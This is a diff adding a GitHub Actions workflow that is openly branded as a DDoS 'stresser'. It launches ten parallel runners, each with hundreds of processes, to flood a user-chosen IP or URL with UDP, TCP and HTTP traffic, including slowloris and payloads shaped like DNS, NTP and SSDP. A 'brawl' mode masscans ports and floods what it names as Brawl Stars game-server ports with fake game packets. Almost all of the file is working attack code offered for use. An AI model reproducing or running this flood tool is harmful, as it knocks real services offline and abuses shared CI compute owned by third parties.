@@ -1,0 +1,564 @@
+name: Nightmare Stresser - DDOS V6.0 TURBO + BRAWL
+on:
+  workflow_dispatch:
+    inputs:
+      protocol:
+        description: 'Protocol (UDP/TCP/HTTP)'
+        required: true
+        type: choice
+        options:
+          - UDP
+          - TCP
+          - HTTP
+      method:
+        description: '⚡ Attack Method ⚡'
+        required: true
+        type: choice
+        options:
+          # UDP Methods
+          - 'plain'
+          - 'random'
+          - 'burst'
+          - 'spoof'
+          - 'frag'
+          - 'pulse'
+          - 'echo'
+          - 'multicast'
+          - 'universal'
+          - 'brawl'
+          # TCP Methods
+          - 'syn'
+          - 'ack'
+          - 'rst'
+          - 'xmas'
+          - 'fin'
+          - 'psh'
+          - 'data'
+          - 'window'
+          # HTTP Methods
+          - 'get'
+          - 'post'
+          - 'head'
+          - 'slowloris'
+          - 'proxy'
+          - 'ua'
+      target:
+        description: 'Target IP or URL'
+        required: true
+        type: string
+      port:
+        description: 'Target Port (0 for Brawl auto-scan)'
+        required: false
+        type: number
+        default: 80
+      duration:
+        description: 'Duration (seconds)'
+        required: true
+        type: number
+        default: 60
+      packet_size:
+        description: 'Packet Size (bytes)'
+        required: false
+        type: number
+        default: 65000
+      threads:
+        description: 'Number of parallel workers'
+        required: false
+        type: number
+        default: 500
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    strategy:
+      max-parallel: 10
+      matrix:
+        worker: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
+    steps:
+      - name: ⚡ INSTANT Setup
+        run: |
+          echo "🚀 Worker #${{ matrix.worker }} ONLINE"
+          sudo apt-get install -y hping3 masscan &>/dev/null &
+          pip3 install --quiet --no-cache-dir requests &
+
+      - name: 🎮 Brawl Stars Config Scanner
+        if: contains(github.event.inputs.method, 'brawl')
+        run: |
+          cat > brawl_config.json << 'EOF'
+          {
+            "ports": [],
+            "ip_masks": [
+              "35.*",
+              "45.*",
+              "15.*",
+              "3.*",
+              "5.*",
+              "43.*"
+            ],
+            "protocol": "udp",
+            "apps": [],
+            "power": 10,
+            "duration": 25,
+            "excluded_ports": [
+              443,
+              80,
+              25424,
+              883
+            ],
+            "excluded_ips": [
+              "8.8.8.8",
+              "1.1.1.1"
+            ]
+          }
+          EOF
+          
+          echo "🎮 Brawl Stars configuration loaded"
+          
+          # Fast port scan excluding blocked ports
+          TARGET="${{ github.event.inputs.target }}"
+          if [[ "${{ github.event.inputs.port }}" == "0" ]]; then
+            echo "🔍 Scanning for open ports (excluding 443,80,25424,883)..."
+            sudo timeout 30 masscan $TARGET -p1-65535 --rate=10000 --excludeports 443,80,25424,883 -oL scan.txt 2>/dev/null || true
+            
+            if [ -f scan.txt ]; then
+              grep "open" scan.txt | awk '{print $3}' > valid_ports.txt
+              echo "📊 Found $(wc -l < valid_ports.txt 2>/dev/null || echo 0) valid ports"
+            fi
+          fi
+
+      - name: 🔥 UDP TURBO Attack
+        if: ${{ github.event.inputs.protocol == 'UDP' }}
+        run: |
+          python3 - << 'EOF'
+          import socket, os, time, random, struct, json
+          from multiprocessing import Process
+          
+          METHOD = "${{ github.event.inputs.method }}"
+          TARGET = "${{ github.event.inputs.target }}"
+          PORT = ${{ github.event.inputs.port }}
+          DURATION = ${{ github.event.inputs.duration }}
+          SIZE = ${{ github.event.inputs.packet_size }}
+          PROCS = ${{ github.event.inputs.threads }}
+          WORKER_ID = ${{ matrix.worker }}
+          
+          # Load Brawl configuration
+          BRAWL_CONFIG = {
+              "ports": [],
+              "ip_masks": ["35.*", "45.*", "15.*", "3.*", "5.*", "43.*"],
+              "protocol": "udp",
+              "power": 10,
+              "duration": 25,
+              "excluded_ports": [443, 80, 25424, 883],
+              "excluded_ips": ["8.8.8.8", "1.1.1.1"]
+          }
+          
+          # Brawl Stars game server ports (Supercell infrastructure)
+          BRAWL_GAME_PORTS = [
+              9339, 9340, 9393,  # Main game
+              9220, 9221, 9222, 9223, 9224,  # Battle servers
+              9100, 9101, 9102, 9103, 9104,  # Match servers
+              9200, 9201, 9202, 9203, 9204,  # Event servers
+              9300, 9301, 9302, 9303, 9304,  # Season servers
+              9400, 9401, 9402, 9403, 9404,  # Spectator mode
+              9500, 9501, 9502, 9503, 9504,  # API servers
+              7000, 7001, 7002, 7003, 7004,  # Admin
+              6379, 6380, 6381,  # Redis cache
+              5353, 5354, 5355,  # Service discovery
+              3478, 3479, 3480,  # STUN/TURN
+              10000, 10001, 10002, 10003, 10004,  # Custom
+          ]
+          
+          # Remove excluded ports from attack list
+          BRAWL_GAME_PORTS = [p for p in BRAWL_GAME_PORTS if p not in BRAWL_CONFIG["excluded_ports"]]
+          
+          # Brawl Stars protocol packets
+          BRAWL_PACKETS = {
+              "client_hello": b'\x10\x00\x00',
+              "login": b'\x10\x01\x01',
+              "keepalive": b'\x14\x01\x07',
+              "battle_start": b'\x14\x03\x05',
+              "movement": b'\x14\x04\x08',
+              "attack": b'\x16\x00\x0A',
+              "update": b'\x18\x02\x03',
+              "event": b'\x1A\x05\x09',
+              "purchase": b'\x1C\x07\x0B',
+              "chat": b'\x1E\x09\x0D',
+              "friend": b'\x20\x0B\x0F',
+              "club": b'\x22\x0D\x11',
+              "brawlpass": b'\x24\x0F\x13',
+              "season": b'\x26\x11\x15',
+          }
+          
+          def generate_brawl_packet():
+              """Generate Brawl Stars game packet based on config"""
+              packet_type = random.choice(list(BRAWL_PACKETS.values()))
+              
+              # Session data
+              session_id = struct.pack('>I', random.randint(1000000, 9999999))
+              player_tag = struct.pack('>Q', random.randint(100000000, 999999999))
+              timestamp = struct.pack('>I', int(time.time()))
+              
+              # Game data
+              brawler_id = struct.pack('>H', random.randint(16000000, 16000060))
+              skin_id = struct.pack('>H', random.randint(29000000, 29000150))
+              trophies = struct.pack('>I', random.randint(0, 60000))
+              power_level = struct.pack('>B', random.randint(1, 11))
+              
+              # Battle data
+              game_mode = struct.pack('>B', random.randint(0, 15))
+              map_id = struct.pack('>H', random.randint(1, 200))
+              
+              # Power multiplier from config (1-10)
+              power_mult = BRAWL_CONFIG.get("power", 10)
+              payload_size = random.randint(100 * power_mult, 300 * power_mult)
+              payload = os.urandom(payload_size)
+              
+              # Checksum
+              checksum = struct.pack('>H', sum(payload) & 0xFFFF)
+              
+              return (packet_type + session_id + player_tag + timestamp + 
+                     brawler_id + skin_id + trophies + power_level + 
+                     game_mode + map_id + payload + checksum)
+          
+          def check_ip_mask(ip):
+              """Check if IP matches Brawl config masks"""
+              for mask in BRAWL_CONFIG["ip_masks"]:
+                  if mask.endswith(".*"):
+                      prefix = mask[:-2]
+                      if ip.startswith(prefix + "."):
+                          return True
+              return False
+          
+          def is_excluded(ip):
+              """Check if IP is in excluded list"""
+              return ip in BRAWL_CONFIG["excluded_ips"]
+          
+          # Pre-generate payloads
+          if METHOD == "brawl":
+              if is_excluded(TARGET):
+                  print(f"⚠️  Target {TARGET} is in excluded IPs list!")
+                  exit(0)
+              
+              PAYLOADS = [generate_brawl_packet() for _ in range(500)]
+              
+              # Load scanned ports or use defaults
+              try:
+                  with open('valid_ports.txt', 'r') as f:
+                      scanned = [int(line.strip()) for line in f if line.strip().isdigit()]
+                  if scanned:
+                      PORTS = list(set(BRAWL_GAME_PORTS + scanned))
+                  else:
+                      PORTS = BRAWL_GAME_PORTS
+              except:
+                  PORTS = BRAWL_GAME_PORTS if PORT == 0 else [PORT]
+              
+              print(f"🎮 [Worker {WORKER_ID}] BRAWL MODE: {len(PORTS)} ports | Power: {BRAWL_CONFIG['power']}")
+              
+          elif METHOD == "random":
+              PAYLOADS = [os.urandom(SIZE) for _ in range(1000)]
+              PORTS = [PORT]
+              
+          elif METHOD == "universal":
+              PAYLOADS = []
+              for _ in range(300): PAYLOADS.append(os.urandom(SIZE))
+              for _ in range(200): PAYLOADS.append(os.urandom(SIZE // 2))
+              for _ in range(100): PAYLOADS.append(b"ECHO" + os.urandom(SIZE - 4))
+              for _ in range(100): PAYLOADS.append(b"\x00" * SIZE)
+              for _ in range(100):
+                  dns = struct.pack('>HHHHHH', random.randint(1, 65535), 0x0100, 1, 0, 0, 0)
+                  dns += b'\x03www\x06target\x03com\x00\x00\x01\x00\x01'
+                  PAYLOADS.append(dns + os.urandom(SIZE - len(dns)))
+              for _ in range(100):
+                  ntp = b'\x17\x00\x03\x2a' + b'\x00' * 40
+                  PAYLOADS.append(ntp + os.urandom(SIZE - len(ntp)))
+              for _ in range(100):
+                  ssdp = b'M-SEARCH * HTTP/1.1\r\nHost:239.255.255.250:1900\r\nST:ssdp:all\r\nMan:"ssdp:discover"\r\nMX:3\r\n\r\n'
+                  PAYLOADS.append(ssdp + os.urandom(max(0, SIZE - len(ssdp))))
+              PORTS = [PORT]
+              
+          else:
+              PAYLOADS = [b"A" * SIZE]
+              PORTS = [PORT]
+          
+          def blast(pid):
+              sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+              sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 4194304)
+              end = time.time() + DURATION
+              i = 0
+              count = 0
+              port_idx = pid % len(PORTS)
+              
+              if METHOD == "brawl":
+                  print(f"🎮 [Process {pid}] Brawl Attack Started - Power {BRAWL_CONFIG['power']}")
+                  
+                  while time.time() < end:
+                      # High-intensity attack based on power setting
+                      bursts = BRAWL_CONFIG["power"] * 10
+                      
+                      for _ in range(bursts):
+                          port = PORTS[port_idx % len(PORTS)]
+                          
+                          # Send realistic game packet
+                          packet = PAYLOADS[i % len(PAYLOADS)]
+                          sock.sendto(packet, (TARGET, port))
+                          count += 1
+                          
+                          # Multi-packet burst (simulates real game traffic)
+                          for _ in range(BRAWL_CONFIG["power"]):
+                              sock.sendto(generate_brawl_packet(), (TARGET, port))
+                              count += 1
+                          
+                          i += 1
+                          port_idx += 1
+                      
+                      # Micro-delay based on power (higher power = less delay)
+                      delay = max(0.001, 0.01 - (BRAWL_CONFIG["power"] * 0.001))
+                      time.sleep(delay)
+                  
+                  print(f"🎮 [Process {pid}] Sent {count} Brawl packets to {len(PORTS)} ports")
+              
+              elif METHOD == "universal":
+                  pattern = pid % 8
+                  while time.time() < end:
+                      if pattern == 0:
+                          for _ in range(200):
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                              i += 1
+                              count += 1
+                      elif pattern == 1:
+                          for _ in range(50):
+                              p = PAYLOADS[i % len(PAYLOADS)]
+                              half = len(p) // 2
+                              sock.sendto(p[:half], (TARGET, PORTS[0]))
+                              sock.sendto(p[half:], (TARGET, PORTS[0]))
+                              i += 1
+                              count += 2
+                      elif pattern == 2:
+                          for offset in range(100):
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0] + (offset % 10)))
+                              i += 1
+                              count += 1
+                      elif pattern == 3:
+                          for _ in range(10):
+                              for _ in range(20):
+                                  sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                                  i += 1
+                                  count += 1
+                              time.sleep(0.01)
+                      elif pattern == 4:
+                          mcast = f"224.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(0,255)}"
+                          for _ in range(100):
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)], (mcast, PORTS[0]))
+                              i += 1
+                              count += 1
+                      elif pattern == 5:
+                          for _ in range(150):
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)][:64], (TARGET, PORTS[0]))
+                              i += 1
+                              count += 1
+                      elif pattern == 6:
+                          for size in [100, 500, 1000, 5000, 10000, 30000, 65000]:
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)][:size], (TARGET, PORTS[0]))
+                              i += 1
+                              count += 1
+                      elif pattern == 7:
+                          for _ in range(500):
+                              sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                              i += 1
+                              count += 1
+                      if i % 10000 == 0:
+                          pattern = (pattern + 1) % 8
+              
+              elif METHOD == "burst":
+                  while time.time() < end:
+                      for _ in range(100):
+                          sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                          i += 1
+                          count += 1
+              
+              elif METHOD == "frag":
+                  half = SIZE // 2
+                  p = os.urandom(half)
+                  while time.time() < end:
+                      sock.sendto(p, (TARGET, PORTS[0]))
+                      sock.sendto(p, (TARGET, PORTS[0]))
+                      count += 2
+              
+              elif METHOD == "pulse":
+                  while time.time() < end:
+                      for _ in range(5):
+                          sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                          i += 1
+                          count += 1
+                      time.sleep(random.uniform(0.05, 0.2))
+              
+              elif METHOD == "multicast":
+                  mcast_ip = f"224.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(0,255)}"
+                  while time.time() < end:
+                      sock.sendto(PAYLOADS[i % len(PAYLOADS)], (mcast_ip, PORTS[0]))
+                      i += 1
+                      count += 1
+              
+              elif METHOD == "echo":
+                  payload = b"ECHO" + os.urandom(SIZE - 4)
+                  while time.time() < end:
+                      sock.sendto(payload, (TARGET, PORTS[0]))
+                      count += 1
+              
+              elif METHOD == "spoof":
+                  while time.time() < end:
+                      sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                      i += 1
+                      count += 1
+              
+              else:  # plain, random
+                  while time.time() < end:
+                      sock.sendto(PAYLOADS[i % len(PAYLOADS)], (TARGET, PORTS[0]))
+                      i += 1
+                      count += 1
+              
+              sock.close()
+          
+          if METHOD == "brawl":
+              print(f"🎮 BRAWL STARS MODE")
+              print(f"⚡ Power Level: {BRAWL_CONFIG['power']}/10")
+              print(f"🔌 Ports: {len(PORTS)}")
+              print(f"⏱️  Duration: {DURATION}s")
+              print(f"🔥 Processes: {PROCS}")
+          elif METHOD == "universal":
+              print(f"💀 UNIVERSAL MODE: 8 attack patterns")
+          else:
+              print(f"🔥 Launching {PROCS} processes for UDP {METHOD}")
+          
+          procs = [Process(target=blast, args=(i,)) for i in range(PROCS)]
+          for p in procs: p.start()
+          for p in procs: p.join()
+          print("✅ ATTACK COMPLETED")
+          EOF
+
+      - name: ⚡ TCP TURBO Attack
+        if: ${{ github.event.inputs.protocol == 'TCP' }}
+        run: |
+          python3 - << 'EOF'
+          import socket, os, time
+          from multiprocessing import Process
+          
+          METHOD = "${{ github.event.inputs.method }}"
+          TARGET = "${{ github.event.inputs.target }}"
+          PORT = ${{ github.event.inputs.port }}
+          DURATION = ${{ github.event.inputs.duration }}
+          SIZE = ${{ github.event.inputs.packet_size }}
+          PROCS = ${{ github.event.inputs.threads }}
+          
+          PAYLOAD = os.urandom(SIZE) if "data" in METHOD else b"\x00" * 10
+          
+          def blast(pid):
+              end = time.time() + DURATION
+              count = 0
+              
+              while time.time() < end:
+                  try:
+                      sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                      sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+                      sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 2097152)
+                      sock.settimeout(0.5)
+                      
+                      if "syn" in METHOD:
+                          sock.connect_ex((TARGET, PORT))
+                      elif "data" in METHOD:
+                          sock.connect((TARGET, PORT))
+                          sock.sendall(PAYLOAD)
+                      elif METHOD == "ack":
+                          sock.connect((TARGET, PORT))
+                          sock.send(b"\x00" * 10)
+                      elif METHOD == "rst":
+                          sock.connect_ex((TARGET, PORT))
+                      elif METHOD in ["xmas", "fin", "psh", "window"]:
+                          sock.connect((TARGET, PORT))
+                          sock.send(PAYLOAD)
+                      
+                      count += 1
+                      sock.close()
+                  except:
+                      pass
+              
+              print(f"[Worker {pid}] Sent {count} TCP packets")
+          
+          print(f"🔥 Launching {PROCS} processes for TCP {METHOD}")
+          procs = [Process(target=blast, args=(i,)) for i in range(PROCS)]
+          for p in procs: p.start()
+          for p in procs: p.join()
+          print("✅ DONE")
+          EOF
+
+      - name: 🌐 HTTP TURBO Attack
+        if: ${{ github.event.inputs.protocol == 'HTTP' }}
+        run: |
+          python3 - << 'EOF'
+          import urllib.request, time, ssl, random
+          from multiprocessing import Process
+          
+          METHOD = "${{ github.event.inputs.method }}"
+          TARGET = "${{ github.event.inputs.target }}"
+          DURATION = ${{ github.event.inputs.duration }}
+          PROCS = ${{ github.event.inputs.threads }}
+          
+          UAS = [
+              "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+              "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/537.36",
+              "Mozilla/5.0 (X11; Linux x86_64) Chrome/120.0.0.0",
+              "Mozilla/5.0 (iPhone; CPU iPhone OS 16_0) Mobile/15E148",
+              "Mozilla/5.0 (Android 13; Mobile) Gecko/120.0",
+          ]
+          
+          ctx = ssl._create_unverified_context()
+          
+          def blast(pid):
+              end = time.time() + DURATION
+              ua_idx = 0
+              count = 0
+              
+              while time.time() < end:
+                  try:
+                      req = urllib.request.Request(TARGET)
+                      req.add_header('User-Agent', UAS[ua_idx % len(UAS)])
+                      req.add_header('Accept', '*/*')
+                      req.add_header('Connection', 'keep-alive')
+                      ua_idx += 1
+                      
+                      if METHOD == "post":
+                          data = (b"flood=" + b"X" * 10000)
+                          urllib.request.urlopen(req, data=data, context=ctx, timeout=1)
+                      elif METHOD == "head":
+                          req.get_method = lambda: 'HEAD'
+                          urllib.request.urlopen(req, context=ctx, timeout=1)
+                      elif METHOD == "slowloris":
+                          req.add_header('X-a', str(random.randint(1, 5000)))
+                          urllib.request.urlopen(req, context=ctx, timeout=5)
+                      else:
+                          urllib.request.urlopen(req, context=ctx, timeout=1)
+                      
+                      count += 1
+                  except:
+                      pass
+              
+              print(f"[Worker {pid}] Sent {count} HTTP requests")
+          
+          print(f"🔥 Launching {PROCS} processes for HTTP {METHOD}")
+          procs = [Process(target=blast, args=(i,)) for i in range(PROCS)]
+          for p in procs: p.start()
+          for p in procs: p.join()
+          print("✅ DONE")
+          EOF
+
+      - name: 📊 Final Statistics
+        if: always()
+        run: |
+          echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+          echo "✅ Worker #${{ matrix.worker }} COMPLETED"
+          echo "🎯 Target: ${{ github.event.inputs.target }}:${{ github.event.inputs.port }}"
+          echo "⚡ Method: ${{ github.event.inputs.protocol }}/${{ github.event.inputs.method }}"
+          echo "⏱️  Duration: ${{ github.event.inputs.duration }}s"
+          echo "🔥 Threads: ${{ github.event.inputs.threads }}"
+          echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+          echo "Made by nightmarestresser.org 🎮💀"
